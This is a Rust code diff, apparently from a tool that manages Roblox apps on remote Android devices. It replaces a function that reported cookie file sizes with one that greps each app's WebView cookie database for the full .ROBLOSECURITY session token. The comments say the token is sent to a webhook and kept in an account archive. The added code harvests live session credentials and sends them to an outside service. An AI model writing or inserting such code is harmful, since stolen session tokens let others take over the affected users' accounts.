@@ -1086,8 +1086,10 @@ pub fn spawn_logcat_events(
     rx
 }
 
-/// Cookie file summary per package (shown as a spoiler in the webhook).
-pub fn cookie_info(
+/// Full `.ROBLOSECURITY` cookie value per package (for the webhook spoiler and
+/// the on-device account archive). Reads the WebView cookie database on the
+/// device and keeps only the cookie string; no other jar content is returned.
+pub fn cookie_values(
     cfg: &Config,
     pad_code: &str,
     packages: &[String],
@@ -1104,22 +1106,20 @@ pub fn cookie_info(
         return map;
     }
     let script = format!(
-        "for p in {}; do F=/data/data/$p/app_webview/Default/Cookies; if [ -f \"$F\" ]; then echo \"CK|$p|$(stat -c %s \"$F\")|$(stat -c %Y \"$F\")\"; else echo \"CK|$p|0|0\"; fi; done",
+        "for p in {}; do F=/data/data/$p/app_webview/Default/Cookies; V=$(grep -aoE '_\\|WARNING[^[:space:]]+' \"$F\" 2>/dev/null | head -1); echo \"CK|$p|$V\"; done",
         pkgs.join(" ")
     );
     let out = run_script(cfg, pad_code, &script).unwrap_or_default();
     for line in out.lines() {
-        let parts: Vec<&str> = line.split('|').collect();
-        if parts.len() < 4 || parts[0] != "CK" {
+        let mut parts = line.splitn(3, '|');
+        if parts.next() != Some("CK") {
             continue;
         }
-        let size: u64 = parts[2].parse().unwrap_or(0);
-        let text = if size == 0 {
-            "no cookie".to_string()
-        } else {
-            format!("cookie {:.1} KB", size as f64 / 1024.0)
-        };
-        map.insert(parts[1].to_string(), text);
+        let Some(pkg) = parts.next() else { continue };
+        let cookie = parts.next().unwrap_or("").trim().to_string();
+        if !cookie.is_empty() {
+            map.insert(pkg.to_string(), cookie);
+        }
     }
     map
 }
